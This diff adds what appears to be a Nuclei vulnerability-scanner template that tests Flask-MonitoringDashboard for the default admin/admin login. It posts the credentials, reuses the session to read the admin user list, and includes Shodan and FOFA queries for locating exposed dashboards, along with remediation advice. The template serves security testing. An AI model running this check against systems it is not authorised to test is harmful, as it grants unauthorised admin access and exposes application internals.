@@ -1,0 +1,56 @@
+id: flask-monitoringdashboard-default-login
+
+info:
+  name: Flask-MonitoringDashboard - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    Flask-MonitoringDashboard, mounted at /dashboard in a Flask application, accepted its built-in default credentials admin/admin. The library creates this admin user from its configuration defaults when no user exists. The template logs in once and then reads the dashboard's user list (Flask-MonitoringDashboard 4.0 and later) to confirm the admin session.
+  impact: |
+    An attacker gets admin access to the dashboard: per-endpoint request profiles, outliers with stack traces and request values, and user management.
+  remediation: |
+    Set USERNAME and PASSWORD in the [authentication] section of the dashboard configuration to a non-default value, and change the password of the existing admin user in the dashboard.
+  reference:
+    - https://github.com/flask-dashboard/Flask-MonitoringDashboard/blob/master/flask_monitoringdashboard/core/config/__init__.py
+    - https://github.com/flask-dashboard/Flask-MonitoringDashboard/blob/master/flask_monitoringdashboard/views/auth.py
+    - https://flask-monitoringdashboard.readthedocs.io/en/latest/configuration.html
+  metadata:
+    max-request: 2
+    vendor: flask-dashboard
+    product: flask-monitoringdashboard
+    shodan-query: http.html:"fmdApp"
+    fofa-query: body="ng-app=\"fmdApp\""
+  tags: default-login,flask,flask-monitoringdashboard,python
+
+variables:
+  username: admin
+  password: admin
+
+http:
+  - raw:
+      - |
+        POST /dashboard/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        name={{username}}&password={{password}}
+
+      - |
+        GET /dashboard/api/users HTTP/1.1
+        Host: {{Hostname}}
+
+    cookie-reuse: true
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code_1 == 302'
+          - 'regex("(?mi)^Location:\\s*(https?://[^/]+)?/dashboard/\\s*$", header_1)'
+          - 'regex("(?mi)^Set-Cookie:\\s*session=", header_1)'
+          - 'status_code_2 == 200 && contains(content_type_2, "application/json")'
+          - 'regex("\"is_admin\"\\s*:\\s*true", body_2) && regex("\"username\"\\s*:\\s*\"", body_2)'
+        condition: and
+
+    extractors:
+      - type: dsl
+        dsl:
+          - username + ":" + password
